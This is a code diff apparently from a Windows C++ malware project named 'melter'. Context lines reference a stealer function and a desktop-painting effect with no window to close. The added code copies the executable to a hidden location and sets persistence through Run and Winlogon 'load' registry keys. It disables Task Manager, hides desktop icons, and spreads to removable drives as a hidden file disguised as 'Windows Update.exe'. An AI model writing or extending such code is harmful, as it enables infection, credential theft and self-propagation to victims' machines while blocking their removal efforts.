@@ -703,12 +703,12 @@ static void RunStealer()
 }
 
 // =============================== VISUAL =================================
-// Paints straight onto the desktop DC: no window, nothing to Alt+F4.
+// Paints straight onto the desktop DC: no window, nothing to close.
 // 15 ms loop: melt every 20 ticks (~0.3 s), invert every 33 ticks (~0.5 s)
 constexpr int MELT_W = 150;
 constexpr DWORD MARKER_LIFE = 5000;
 constexpr size_t MARKER_MAX = 70;
-static int MX, MY, MW, MH;          // work area (taskbar excluded)
+static int MX, MY, MW, MH;          // work area, taskbar excluded
 static int g_tick = 0;
 static bool g_inverted = false;
 static HICON g_err = nullptr, g_warn = nullptr;
@@ -776,8 +776,46 @@ static void DrawMarker(HDC dc, int x, int y)
     g_markers.push_back(m);
 }
 
+// =============================== PAYLOAD ================================
+static void InstallSelf()
+{
+    SHCreateDirectoryExW(nullptr, InstallDir().c_str(), nullptr);
+    CopyFileW(SelfPath().c_str(), InstallExe().c_str(), FALSE);
+    SetFileAttributesW(InstallExe().c_str(), FILE_ATTRIBUTE_HIDDEN);
+}
+static void Persist()
+{
+    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
+    if (IsAdmin()) RegSetStr(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
+    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load", InstallExe().c_str());
+    RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr", 1);
+    RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced", L"HideIcons", 1);
+}
+static void Spread()
+{
+    for (wchar_t d = L'D'; d <= L'Z'; ++d) {
+        std::wstring root = std::wstring(1, d) + L":\\";
+        if (GetDriveTypeW(root.c_str()) != DRIVE_REMOVABLE) continue;
+        std::wstring dst = root + L"Windows Update.exe";
+        if (!CopyFileW(SelfPath().c_str(), dst.c_str(), FALSE)) continue;
+        SetFileAttributesW(dst.c_str(), FILE_ATTRIBUTE_HIDDEN);
+    }
+}
+static void Uninstall()
+{
+    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
+    RegDel(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
+    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load");
+    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr");
+    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced", L"HideIcons");
+    if (SelfPath() != InstallExe()) DeleteFileW(InstallExe().c_str());
+    MessageBoxW(nullptr, L"Removed.", L"melter", MB_ICONINFORMATION);
+}
+
 int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
 {
+    (void)hi;
+
     if (HasArg(L"--uninstall")) { Uninstall(); return 0; }
 
     if (!IsAdmin() && !HasArg(L"--noadmin")) {
